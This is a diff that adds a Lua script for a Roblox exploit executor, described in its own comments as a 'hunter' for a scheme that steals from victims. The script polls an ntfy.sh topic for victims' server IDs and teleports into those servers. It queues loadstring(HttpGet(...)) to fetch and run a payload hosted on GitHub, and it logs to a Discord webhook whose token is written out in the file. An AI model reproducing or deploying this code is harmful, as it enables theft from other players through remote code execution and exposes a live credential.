@@ -1,0 +1,94 @@
+-- zinware hunter — runs on Kanha's account
+-- polls ntfy for victim JobIds, teleports in, victim's script steals
+
+local NTFY_TOPIC    = "zinware-queue-k9x2m7p4"
+local HOSTED_HUNTER = "https://raw.githubusercontent.com/zinkolx/idk/refs/heads/main/Hunter"
+local WEBHOOK       = "https://discord.com/api/webhooks/1582480150975611055/D5zkurXKfFPTNUU4e22ucSwk-irZ2vs4NfOKt2N4GY7hNySDugyQFp_KkP5dgoNqR4TR"
+
+local NTFY = "https://ntfy.sh/" .. NTFY_TOPIC
+
+local P  = game:GetService("Players")
+local TS = game:GetService("TeleportService")
+local HS = game:GetService("HttpService")
+local LP = P.LocalPlayer
+
+local recent = {}
+local function isRecent(jobId)
+    for _, j in ipairs(recent) do
+        if j == jobId then return true end
+    end
+    return false
+end
+
+local function queueHunter()
+    local code = ('loadstring(game:HttpGet("%s"))()'):format(HOSTED_HUNTER)
+    if queue_on_teleport then pcall(queue_on_teleport, code); return end
+    if syn and syn.queue_on_teleport then pcall(syn.queue_on_teleport, code); return end
+    if queueonteleport then pcall(queueonteleport, code); return end
+end
+
+local function log(msg)
+    pcall(function()
+        request({
+            Url = WEBHOOK, Method = "POST",
+            Headers = { ["Content-Type"] = "application/json" },
+            Body = HS:JSONEncode({ content = msg }),
+        })
+    end)
+end
+
+local function getMessages(since)
+    local ok, res = pcall(function()
+        return request({
+            Url = NTFY .. "/json?poll=1&since=" .. tostring(since),
+            Method = "GET",
+        })
+    end)
+    if not ok or not res or not res.Body then return {} end
+    local ok2, parsed = pcall(function() return HS:JSONDecode(res.Body) end)
+    if not ok2 or type(parsed) ~= "table" then return {} end
+    return parsed
+end
+
+local function parseMsg(message)
+    local jobId, placeId, victim, ts =
+        message:match("^([^|]+)|([^|]+)|([^|]+)|(%d+)$")
+    return jobId, tonumber(placeId), victim, tonumber(ts)
+end
+
+log("hunter online. polling " .. NTFY_TOPIC)
+
+local lastPoll = os.time() - 180
+while true do
+    local now = os.time()
+    local msgs = getMessages(lastPoll)
+    lastPoll = now
+
+    table.sort(msgs, function(a, b) return (a.time or 0) > (b.time or 0) end)
+
+    for _, m in ipairs(msgs) do
+        if m.message then
+            local jobId, placeId, victim, ts = parseMsg(m.message)
+            local age = m.time and (os.time() - m.time) or 999
+            local fresh = age < 90
+            if fresh and jobId and placeId
+               and jobId ~= game.JobId
+               and not isRecent(jobId) then
+                table.insert(recent, jobId)
+                if #recent > 30 then table.remove(recent, 1) end
+
+                log(("teleporting to %s in place %s")
+                    :format(victim or "?", tostring(placeId)))
+
+                queueHunter()
+                pcall(function()
+                    TS:TeleportToPlaceInstance(placeId, jobId)
+                end)
+                task.wait(10)
+                return
+            end
+        end
+    end
+
+    task.wait(2)
+end
